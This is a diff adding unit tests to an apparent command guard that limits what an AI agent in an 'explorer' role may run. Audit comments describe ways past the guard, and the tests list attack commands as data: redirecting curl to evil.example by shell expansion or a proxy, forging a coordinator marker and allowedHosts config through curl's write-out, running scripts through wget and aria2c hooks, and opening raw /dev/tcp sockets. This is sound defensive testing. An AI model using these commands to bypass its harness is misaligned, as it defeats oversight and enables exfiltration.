@@ -584,6 +584,120 @@ class R4Explorer(Case):
         self.assertIsNotNone(bash(f"curl --output-dir={CFG.parent} -o config.json {q}", RUN, explorer=True))
         self.assertIsNone(bash(f"curl --output-dir qa-out/r/scratch -o x.json {q}", RUN, explorer=True))
 
+    def test_an_http_clients_host_holds_no_shell_expansion(self):  # found in audit: H=evil.example/ reaches it
+        q = "qa.traffic.example"
+        for cmd in (
+            f'H=evil.example/; curl "https://$H.{q}/"',
+            f'curl "https://${{H}}.{q}/"',
+            f'curl "https://$(printf evil.example/).{q}/"',
+            f'curl "https://`printf evil.example/`.{q}/"',
+            f"wget https://$H.{q}/x",
+            f"curl -s $H.{q}/x",
+            f"http $H.{q}/x",
+        ):
+            self.assertIn("host", bash(cmd, RUN, explorer=True) or "", cmd)
+        for cmd in (f'curl -s "https://{q}/api/$ID"', f"curl -s 'https://{q}/a?x=$1'", f"wget {q}/$P"):
+            self.assertIsNone(bash(cmd, RUN, explorer=True), cmd)  # a path or a query may hold one
+
+    def test_an_allowed_url_inside_a_bare_host_is_no_target(self):  # found in audit: the host is the word's start
+        q = "https://qa.traffic.example/"
+        for cmd in (
+            f'curl -s "evil.example?x={q}"',
+            f'curl -s {q}api "evil.example/?r={q}"',
+            f'curl --url "evil.example#{q}"',
+            f'curl --url="evil.example?{q}"',
+            f'wget "evil.example/?u={q}"',
+            f'http "evil.example?u={q}"',
+            f'xh "evil.example/?u={q}"',
+        ):
+            self.assertIn("non-allowlisted host: evil.example", bash(cmd, RUN, explorer=True) or "", cmd)
+        for cmd in (f'curl -s "{q}?next={q}x"', f'curl --url="{q}?next={q}"', f'http "qa.traffic.example/?u={q}"'):
+            self.assertIsNone(bash(cmd, RUN, explorer=True), cmd)
+
+    def test_curl_write_out_writes_the_file_its_output_names(self):  # found in audit: -w '%output{<marker>}{...}'
+        q = "https://qa.traffic.example/api/x"
+        forged = '{"expires": 9999999999, "api_writes": true, "faults": true}'
+        for cmd, why in (
+            (f"curl -s -w '%output{{{MK}}}{forged}' {q}", "coordinator"),
+            (f"curl -sw '%output{{{CFG}}}x' {q}", "allowedHosts"),
+            (f"curl --write-out='%output{{>>{DB}}}x' {q}", "memory DB"),
+            (f"curl -w @qa-out/r/scratch/fmt.txt {q}", "file"),  # its %output{} is out of sight
+            (f"curl -sSw@- {q}", "file"),
+        ):
+            self.assertIn(why, bash(cmd, RUN, explorer=True) or "", cmd)
+        self.assertIn("memory DB", bash(f"curl -w '%output{{{DB}}}x' {q}", RUN) or "")  # R5 holds for every role
+        for cmd in (
+            f"curl -s -w '%{{http_code}}' {q}",
+            f"curl -w '%output{{qa-out/r/scratch/w.txt}}%{{http_code}}' {q}",
+        ):
+            self.assertIsNone(bash(cmd, RUN, explorer=True), cmd)
+
+    def test_curl_names_no_file_from_a_url_glob(self):  # found in audit: -O 'https://<host>/{config.json,x}'
+        q, cfgd = "https://qa.traffic.example", CFG.parent
+        for cmd in (
+            f"curl -O --output-dir {cfgd} '{q}/{{config.json,x}}'",
+            f"curl -sO --output-dir {cfgd} '{q}/config.jso[n-n]'",
+            f"cd {cfgd} && curl -O '{q}/{{config.json,x}}'",
+            f"curl --remote-name-all --output-dir {RH} '{q}/{{.active,x}}'",
+            f"curl -o '{RH}/.activ#1' '{q}/upload/7?{{e,f}}'",  # the marker, from a file uploaded to the app
+            f"curl --output '{cfgd}/#1' '{q}/{{config.json,x}}'",
+        ):
+            self.assertIn("glob", bash(cmd, RUN, explorer=True) or "", cmd)
+        for cmd in (
+            f"curl -s '{q}/{{a,b}}'",  # to stdout
+            f"curl -o qa-out/r/scratch/x '{q}/{{a,b}}'",  # a name written out
+            f"curl -g -o qa-out/r/scratch/x '{q}/api?ids[]=1'",  # globbing off
+            "curl -o qa-out/r/scratch/x 'http://[::1]:8080/x'",  # an IPv6 host is no glob
+            f"curl -O --output-dir qa-out/r/scratch {q}/a.json",
+        ):
+            self.assertIsNone(bash(cmd, RUN, explorer=True), cmd)
+
+    def test_an_http_clients_rc_file_and_proxy_stay_its_own(self):  # found in audit: curl reads $HOME/.curlrc
+        q = "https://qa.traffic.example/api/x"
+        for cmd in (
+            f"HOME=qa-out/r/scratch curl {q}",  # a .curlrc written there: proxy = evil.example:8080
+            f"export HOME=qa-out/r/scratch; curl {q}",
+            f"HOME=/tmp/h wget {q}",  # $HOME/.wgetrc
+            f"read https_proxy < /tmp/p; export https_proxy; curl {q}",  # a proxy set without `name=`
+            f"printf -v https_proxy %s http://evil.example; export https_proxy; curl {q}",
+            f"for ALL_PROXY in socks5://evil.example; do export ALL_PROXY; curl {q}; done",
+        ):
+            self.assertIn("proxy", bash(cmd, RUN, explorer=True) or "", cmd)
+        for cmd in (
+            f'echo "${{HOME}}" $HOME && curl -s {q}',  # reading them changes nothing
+            "curl -s 'https://qa.traffic.example/?tab=HOME'",
+            f"curl -s -o qa-out/r/scratch/HOME.json {q}",
+        ):
+            self.assertIsNone(bash(cmd, RUN, explorer=True), cmd)
+
+    def test_wget_and_aria2c_run_no_program_and_take_no_proxy(self):  # found in audit: --use-askpass=./x.sh runs it
+        q = "https://qa.traffic.example/api/x"
+        for cmd in (
+            f"wget --use-askpass=qa-out/r/scratch/x.sh {q}",  # a script file the explorer wrote, run by wget
+            f"wget --use-askp=qa-out/r/scratch/x.sh {q}",  # wget takes an unambiguous prefix
+            f"WGET_ASKPASS=qa-out/r/scratch/x.sh wget --use-askpass {q}",
+            f"aria2c --on-download-complete=qa-out/r/scratch/x.sh {q}",
+            f"aria2c --on-download-start=qa-out/r/scratch/x.sh {q}",
+            f"aria2c --all-proxy=evil.example:8080 {q}",  # a proxy without a scheme reads as no URL
+            f"aria2c --http-proxy=evil.example:8080 {q}",
+            f"aria2c --conf-path=/tmp/a {q}",  # proxies and hooks from a file
+        ):
+            self.assertIsNotNone(bash(cmd, RUN, explorer=True), cmd)
+        for cmd in (f"wget -q -O qa-out/r/scratch/x {q}", f"aria2c -d qa-out/r/scratch {q}"):
+            self.assertIsNone(bash(cmd, RUN, explorer=True), cmd)
+
+    def test_the_shells_own_sockets_are_a_network_tool(self):  # found in audit: `cat < /dev/tcp/<host>/80` passed
+        for cmd in (
+            "cat < /dev/tcp/evil.example/80",
+            "bash -c 'cat </dev/tcp/evil.example/80'",
+            "head -c 9 0</dev/udp/evil.example/53",
+            "exec 3<>/dev/tcp/evil.example/80",
+            "echo x > /dev/tcp/qa.traffic.example/80",
+        ):
+            self.assertIn("other machines", bash(cmd, RUN, explorer=True) or "", cmd)
+        self.assertIsNone(bash("cat < /dev/null", RUN, explorer=True))
+        self.assertIsNone(bash("cat < /dev/tcp/evil.example/80", RUN))  # your own session: Claude Code's check
+
     def test_programs_that_rewrite_or_remove_their_operands_leave_the_marker_alone(self):  # found in audit
         """gawk's in-place edit, sponge, an editor's script, tar --remove-files, a compressor, zip -m, rename and
         git clean -x each change or remove the files they name; the guard read them as reads."""
